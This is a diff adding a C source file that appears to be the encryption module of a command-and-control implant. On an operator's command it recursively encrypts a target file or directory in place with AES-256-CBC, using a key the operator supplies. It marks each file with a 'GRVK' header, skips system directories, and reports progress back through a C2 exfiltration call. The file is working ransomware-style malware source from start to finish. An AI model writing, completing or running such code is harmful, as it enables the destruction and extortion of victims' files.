@@ -1,0 +1,385 @@
+#include "mod_encrypt.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifdef _WIN32
+#include <windows.h>
+#include <bcrypt.h>
+#pragma comment(lib, "bcrypt.lib")
+#else
+#include <unistd.h>
+#include <dirent.h>
+#include <fcntl.h>
+#include <sys/stat.h>
+#endif
+
+#define ENC_MAGIC    "GRVK"
+#define ENC_MAGIC_SZ 4
+#define AES_KEY_SZ   32
+#define AES_IV_SZ    16
+#define AES_BLK_SZ   16
+
+int mod_encrypt_init(void) {
+    return 0;
+}
+
+void mod_encrypt_cleanup(void) {
+}
+
+static int hex_to_bytes(const char *hex, unsigned char *out, int max_len) {
+    int len = 0;
+    while (hex[0] && hex[1] && len < max_len) {
+        unsigned int b;
+        char tmp[3] = { hex[0], hex[1], '\0' };
+        if (sscanf(tmp, "%02x", &b) != 1) break;
+        out[len++] = (unsigned char)b;
+        hex += 2;
+    }
+    return len;
+}
+
+static void gen_random_bytes(unsigned char *buf, int len) {
+#ifdef _WIN32
+    BCryptGenRandom(NULL, buf, (ULONG)len, BCRYPT_USE_SYSTEM_PREFERRED_RNG);
+#else
+    int fd = open("/dev/urandom", O_RDONLY);
+    if (fd >= 0) {
+        read(fd, buf, len);
+        close(fd);
+    }
+#endif
+}
+
+#ifdef _WIN32
+
+static int aes256_cbc_encrypt(const unsigned char *key, const unsigned char *iv,
+                               const unsigned char *in, int in_len,
+                               unsigned char *out, int *out_len) {
+    BCRYPT_ALG_HANDLE hAlg = NULL;
+    BCRYPT_KEY_HANDLE hKey = NULL;
+    NTSTATUS st;
+    int ret = 0;
+
+    st = BCryptOpenAlgorithmProvider(&hAlg, BCRYPT_AES_ALGORITHM, NULL, 0);
+    if (!BCRYPT_SUCCESS(st)) return 0;
+
+    st = BCryptSetProperty(hAlg, BCRYPT_CHAINING_MODE, (PUCHAR)BCRYPT_CHAIN_MODE_CBC,
+                           sizeof(BCRYPT_CHAIN_MODE_CBC), 0);
+    if (!BCRYPT_SUCCESS(st)) { BCryptCloseAlgorithmProvider(hAlg, 0); return 0; }
+
+    st = BCryptGenerateSymmetricKey(hAlg, &hKey, NULL, 0, (PUCHAR)key, AES_KEY_SZ, 0);
+    if (!BCRYPT_SUCCESS(st)) { BCryptCloseAlgorithmProvider(hAlg, 0); return 0; }
+
+    int pad_len = AES_BLK_SZ - (in_len % AES_BLK_SZ);
+    int total = in_len + pad_len;
+    unsigned char *padded = (unsigned char *)malloc(total);
+    if (!padded) { BCryptDestroyKey(hKey); BCryptCloseAlgorithmProvider(hAlg, 0); return 0; }
+    memcpy(padded, in, in_len);
+    memset(padded + in_len, pad_len, pad_len);
+
+    unsigned char iv_copy[AES_IV_SZ];
+    memcpy(iv_copy, iv, AES_IV_SZ);
+
+    ULONG result = 0;
+    st = BCryptEncrypt(hKey, padded, (ULONG)total, NULL, iv_copy, AES_IV_SZ,
+                       out, (ULONG)total, &result, 0);
+    if (BCRYPT_SUCCESS(st)) {
+        *out_len = (int)result;
+        ret = 1;
+    }
+
+    free(padded);
+    BCryptDestroyKey(hKey);
+    BCryptCloseAlgorithmProvider(hAlg, 0);
+    return ret;
+}
+
+#else
+
+static void aes256_key_expansion(const unsigned char *key, unsigned char *round_keys);
+static void aes256_encrypt_block(const unsigned char *round_keys, const unsigned char *in, unsigned char *out);
+
+static const unsigned char _sbox[256] = {
+    0x63,0x7c,0x77,0x7b,0xf2,0x6b,0x6f,0xc5,0x30,0x01,0x67,0x2b,0xfe,0xd7,0xab,0x76,
+    0xca,0x82,0xc9,0x7d,0xfa,0x59,0x47,0xf0,0xad,0xd4,0xa2,0xaf,0x9c,0xa4,0x72,0xc0,
+    0xb7,0xfd,0x93,0x26,0x36,0x3f,0xf7,0xcc,0x34,0xa5,0xe5,0xf1,0x71,0xd8,0x31,0x15,
+    0x04,0xc7,0x23,0xc3,0x18,0x96,0x05,0x9a,0x07,0x12,0x80,0xe2,0xeb,0x27,0xb2,0x75,
+    0x09,0x83,0x2c,0x1a,0x1b,0x6e,0x5a,0xa0,0x52,0x3b,0xd6,0xb3,0x29,0xe3,0x2f,0x84,
+    0x53,0xd1,0x00,0xed,0x20,0xfc,0xb1,0x5b,0x6a,0xcb,0xbe,0x39,0x4a,0x4c,0x58,0xcf,
+    0xd0,0xef,0xaa,0xfb,0x43,0x4d,0x33,0x85,0x45,0xf9,0x02,0x7f,0x50,0x3c,0x9f,0xa8,
+    0x51,0xa3,0x40,0x8f,0x92,0x9d,0x38,0xf5,0xbc,0xb6,0xda,0x21,0x10,0xff,0xf3,0xd2,
+    0xcd,0x0c,0x13,0xec,0x5f,0x97,0x44,0x17,0xc4,0xa7,0x7e,0x3d,0x64,0x5d,0x19,0x73,
+    0x60,0x81,0x4f,0xdc,0x22,0x2a,0x90,0x88,0x46,0xee,0xb8,0x14,0xde,0x5e,0x0b,0xdb,
+    0xe0,0x32,0x3a,0x0a,0x49,0x06,0x24,0x5c,0xc2,0xd3,0xac,0x62,0x91,0x95,0xe4,0x79,
+    0xe7,0xc8,0x37,0x6d,0x8d,0xd5,0x4e,0xa9,0x6c,0x56,0xf4,0xea,0x65,0x7a,0xae,0x08,
+    0xba,0x78,0x25,0x2e,0x1c,0xa6,0xb4,0xc6,0xe8,0xdd,0x74,0x1f,0x4b,0xbd,0x8b,0x8a,
+    0x70,0x3e,0xb5,0x66,0x48,0x03,0xf6,0x0e,0x61,0x35,0x57,0xb9,0x86,0xc1,0x1d,0x9e,
+    0xe1,0xf8,0x98,0x11,0x69,0xd9,0x8e,0x94,0x9b,0x1e,0x87,0xe9,0xce,0x55,0x28,0xdf,
+    0x8c,0xa1,0x89,0x0d,0xbf,0xe6,0x42,0x68,0x41,0x99,0x2d,0x0f,0xb0,0x54,0xbb,0x16
+};
+
+static const unsigned char _rcon[11] = {
+    0x00, 0x01, 0x02, 0x04, 0x08, 0x10, 0x20, 0x40, 0x80, 0x1b, 0x36
+};
+
+static unsigned char _xtime(unsigned char x) { return (x << 1) ^ ((x >> 7) * 0x1b); }
+
+static void aes256_key_expansion(const unsigned char *key, unsigned char *rk) {
+    memcpy(rk, key, 32);
+    unsigned char temp[4];
+    int i;
+    for (i = 8; i < 60; i++) {
+        memcpy(temp, rk + (i - 1) * 4, 4);
+        if (i % 8 == 0) {
+            unsigned char t = temp[0];
+            temp[0] = _sbox[temp[1]] ^ _rcon[i / 8];
+            temp[1] = _sbox[temp[2]];
+            temp[2] = _sbox[temp[3]];
+            temp[3] = _sbox[t];
+        } else if (i % 8 == 4) {
+            temp[0] = _sbox[temp[0]];
+            temp[1] = _sbox[temp[1]];
+            temp[2] = _sbox[temp[2]];
+            temp[3] = _sbox[temp[3]];
+        }
+        rk[i * 4 + 0] = rk[(i - 8) * 4 + 0] ^ temp[0];
+        rk[i * 4 + 1] = rk[(i - 8) * 4 + 1] ^ temp[1];
+        rk[i * 4 + 2] = rk[(i - 8) * 4 + 2] ^ temp[2];
+        rk[i * 4 + 3] = rk[(i - 8) * 4 + 3] ^ temp[3];
+    }
+}
+
+static void _sub_bytes(unsigned char *s) { for (int i = 0; i < 16; i++) s[i] = _sbox[s[i]]; }
+static void _shift_rows(unsigned char *s) {
+    unsigned char t;
+    t = s[1]; s[1] = s[5]; s[5] = s[9]; s[9] = s[13]; s[13] = t;
+    t = s[2]; s[2] = s[10]; s[10] = t; t = s[6]; s[6] = s[14]; s[14] = t;
+    t = s[15]; s[15] = s[11]; s[11] = s[7]; s[7] = s[3]; s[3] = t;
+}
+static void _mix_columns(unsigned char *s) {
+    for (int i = 0; i < 4; i++) {
+        int c = i * 4;
+        unsigned char a0 = s[c], a1 = s[c+1], a2 = s[c+2], a3 = s[c+3];
+        unsigned char h = a0 ^ a1 ^ a2 ^ a3;
+        s[c]   ^= h ^ _xtime(a0 ^ a1);
+        s[c+1] ^= h ^ _xtime(a1 ^ a2);
+        s[c+2] ^= h ^ _xtime(a2 ^ a3);
+        s[c+3] ^= h ^ _xtime(a3 ^ a0);
+    }
+}
+static void _add_rk(unsigned char *s, const unsigned char *rk) { for (int i = 0; i < 16; i++) s[i] ^= rk[i]; }
+
+static void aes256_encrypt_block(const unsigned char *rk, const unsigned char *in, unsigned char *out) {
+    unsigned char state[16];
+    memcpy(state, in, 16);
+    _add_rk(state, rk);
+    for (int r = 1; r < 14; r++) {
+        _sub_bytes(state);
+        _shift_rows(state);
+        _mix_columns(state);
+        _add_rk(state, rk + r * 16);
+    }
+    _sub_bytes(state);
+    _shift_rows(state);
+    _add_rk(state, rk + 14 * 16);
+    memcpy(out, state, 16);
+}
+
+static int aes256_cbc_encrypt(const unsigned char *key, const unsigned char *iv,
+                               const unsigned char *in, int in_len,
+                               unsigned char *out, int *out_len) {
+    unsigned char rk[240];
+    aes256_key_expansion(key, rk);
+
+    int pad_len = AES_BLK_SZ - (in_len % AES_BLK_SZ);
+    int total = in_len + pad_len;
+
+    unsigned char *padded = (unsigned char *)malloc(total);
+    if (!padded) return 0;
+    memcpy(padded, in, in_len);
+    memset(padded + in_len, pad_len, pad_len);
+
+    unsigned char prev[AES_BLK_SZ];
+    memcpy(prev, iv, AES_BLK_SZ);
+
+    for (int off = 0; off < total; off += AES_BLK_SZ) {
+        unsigned char blk[AES_BLK_SZ];
+        for (int j = 0; j < AES_BLK_SZ; j++)
+            blk[j] = padded[off + j] ^ prev[j];
+        aes256_encrypt_block(rk, blk, out + off);
+        memcpy(prev, out + off, AES_BLK_SZ);
+    }
+
+    free(padded);
+    *out_len = total;
+    return 1;
+}
+
+#endif
+
+static int is_already_encrypted(const char *path) {
+    FILE *f = fopen(path, "rb");
+    if (!f) return 1;
+    char magic[ENC_MAGIC_SZ];
+    int n = (int)fread(magic, 1, ENC_MAGIC_SZ, f);
+    fclose(f);
+    if (n == ENC_MAGIC_SZ && memcmp(magic, ENC_MAGIC, ENC_MAGIC_SZ) == 0) return 1;
+    return 0;
+}
+
+static int encrypt_single_file(const char *path, const unsigned char *key) {
+    if (is_already_encrypted(path)) return 0;
+
+    FILE *f = fopen(path, "rb");
+    if (!f) return 0;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (sz <= 0 || sz > 500L * 1024 * 1024) { fclose(f); return 0; }
+
+    unsigned char *plain = (unsigned char *)malloc(sz);
+    if (!plain) { fclose(f); return 0; }
+    fread(plain, 1, sz, f);
+    fclose(f);
+
+    unsigned char iv[AES_IV_SZ];
+    gen_random_bytes(iv, AES_IV_SZ);
+
+    int enc_buf_sz = (int)sz + AES_BLK_SZ;
+    unsigned char *enc = (unsigned char *)malloc(enc_buf_sz);
+    if (!enc) { free(plain); return 0; }
+
+    int enc_len = 0;
+    if (!aes256_cbc_encrypt(key, iv, plain, (int)sz, enc, &enc_len)) {
+        free(plain); free(enc);
+        return 0;
+    }
+    free(plain);
+
+    f = fopen(path, "wb");
+    if (!f) { free(enc); return 0; }
+
+    fwrite(ENC_MAGIC, 1, ENC_MAGIC_SZ, f);
+
+    unsigned char sz_bytes[4];
+    sz_bytes[0] = (unsigned char)(sz & 0xff);
+    sz_bytes[1] = (unsigned char)((sz >> 8) & 0xff);
+    sz_bytes[2] = (unsigned char)((sz >> 16) & 0xff);
+    sz_bytes[3] = (unsigned char)((sz >> 24) & 0xff);
+    fwrite(sz_bytes, 1, 4, f);
+
+    fwrite(iv, 1, AES_IV_SZ, f);
+    fwrite(enc, 1, enc_len, f);
+    fclose(f);
+    free(enc);
+    return 1;
+}
+
+#ifdef _WIN32
+
+static int encrypt_directory(const char *path, const unsigned char *key, int *count) {
+    char search[MAX_PATH + 4];
+    snprintf(search, sizeof(search), "%s\\*", path);
+    WIN32_FIND_DATAA fd;
+    HANDLE h = FindFirstFileA(search, &fd);
+    if (h == INVALID_HANDLE_VALUE) return 0;
+    do {
+        if (strcmp(fd.cFileName, ".") == 0 || strcmp(fd.cFileName, "..") == 0) continue;
+        char full[MAX_PATH * 2];
+        snprintf(full, sizeof(full), "%s\\%s", path, fd.cFileName);
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+            encrypt_directory(full, key, count);
+        } else {
+            if (encrypt_single_file(full, key)) (*count)++;
+        }
+    } while (FindNextFileA(h, &fd));
+    FindClose(h);
+    return 1;
+}
+
+#else
+
+static int encrypt_directory(const char *path, const unsigned char *key, int *count) {
+    DIR *d = opendir(path);
+    if (!d) return 0;
+    struct dirent *ent;
+    while ((ent = readdir(d)) != NULL) {
+        if (strcmp(ent->d_name, ".") == 0 || strcmp(ent->d_name, "..") == 0) continue;
+        if (strcmp(ent->d_name, "proc") == 0 || strcmp(ent->d_name, "sys") == 0 ||
+            strcmp(ent->d_name, "dev") == 0) continue;
+        char full[4096];
+        snprintf(full, sizeof(full), "%s/%s", path, ent->d_name);
+        struct stat st;
+        if (lstat(full, &st) != 0) continue;
+        if (S_ISDIR(st.st_mode)) {
+            encrypt_directory(full, key, count);
+        } else if (S_ISREG(st.st_mode)) {
+            if (encrypt_single_file(full, key)) (*count)++;
+        }
+    }
+    closedir(d);
+    return 1;
+}
+
+#endif
+
+int mod_encrypt_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+void mod_encrypt_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) return;
+
+    char arg_buf[2048];
+    strncpy(arg_buf, arg, sizeof(arg_buf) - 1);
+    arg_buf[sizeof(arg_buf) - 1] = '\0';
+
+    char *sep = strchr(arg_buf, '|');
+    if (!sep) return;
+    *sep = '\0';
+    const char *key_hex = arg_buf;
+    const char *target = sep + 1;
+
+    unsigned char key[AES_KEY_SZ];
+    if (hex_to_bytes(key_hex, key, AES_KEY_SZ) != AES_KEY_SZ) {
+        c2_exfil("ENCRYPT", "bad_key", 7);
+        return;
+    }
+
+    c2_exfil("ENCRYPT", "started", 7);
+
+    int count = 0;
+
+#ifdef _WIN32
+    DWORD attr = GetFileAttributesA(target);
+    if (attr == INVALID_FILE_ATTRIBUTES) {
+        c2_exfil("ENCRYPT", "not_found", 9);
+    } else if (attr & FILE_ATTRIBUTE_DIRECTORY) {
+        encrypt_directory(target, key, &count);
+    } else {
+        if (encrypt_single_file(target, key)) count++;
+    }
+#else
+    struct stat st;
+    if (stat(target, &st) != 0) {
+        c2_exfil("ENCRYPT", "not_found", 9);
+    } else if (S_ISDIR(st.st_mode)) {
+        encrypt_directory(target, key, &count);
+    } else {
+        if (encrypt_single_file(target, key)) count++;
+    }
+#endif
+
+    char msg[64];
+    int mlen = snprintf(msg, sizeof(msg), "done:%d", count);
+    c2_exfil("ENCRYPT", msg, mlen);
+
+    memset(key, 0, AES_KEY_SZ);
+}
